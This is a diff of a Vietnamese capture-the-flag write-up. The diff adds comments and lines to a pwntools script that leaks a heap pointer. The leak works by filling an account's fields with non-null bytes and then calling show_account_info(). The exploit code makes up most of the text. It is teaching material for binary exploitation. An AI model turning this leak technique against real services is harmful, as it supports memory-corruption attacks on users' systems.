@@ -70,7 +70,7 @@ Trong hàm `show_account_info()` thì có một số thành phần được in r
 Nếu tạo 1 tài khoản nhập full BYTE không có NULL rồi dùng `show_account_info()` thì có thể nối chuỗi leak Heap ở con trỏ `*next` .
 
 ```py
-p.sendlineafter(b'choice:',b'1')
+p.sendlineafter(b'choice:',b'1')    //Tạo tài khoản
 p.sendafter(b'username:',b'A'*0x20)
 p.sendafter(b'password:',b'A'*0x20)
 p.sendafter(b'number:',b'A'*0x10)
@@ -78,9 +78,16 @@ p.sendlineafter(b'balance:',str(0x1010101010101010).encode())
 p.sendlineafter(b'(MB):',str(0x1010101010101010).encode())
 p.sendlineafter(b'minutes:',str(0x1010101010101010).encode())
 
-p.sendlineafter(b'choice:',b'2')
+p.sendlineafter(b'choice:',b'2')    //đăng nhập 
 p.sendafter(b'username:',b'A'*0x20)
 p.sendafter(b'password:',b'A'*0x20)
+
+p.sendlineafter(b'choice:',b'5')    //gọi show_account_info()
+p.recvuntil(b'\x10'*0x18)
+heap_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('Heap Leak:'+hex(heap_leak))
 ```
+
+<img width="1046" height="650" alt="image" src="https://github.com/user-attachments/assets/d5d2380b-35d6-4650-a8fd-709affc1de56" />
 
 
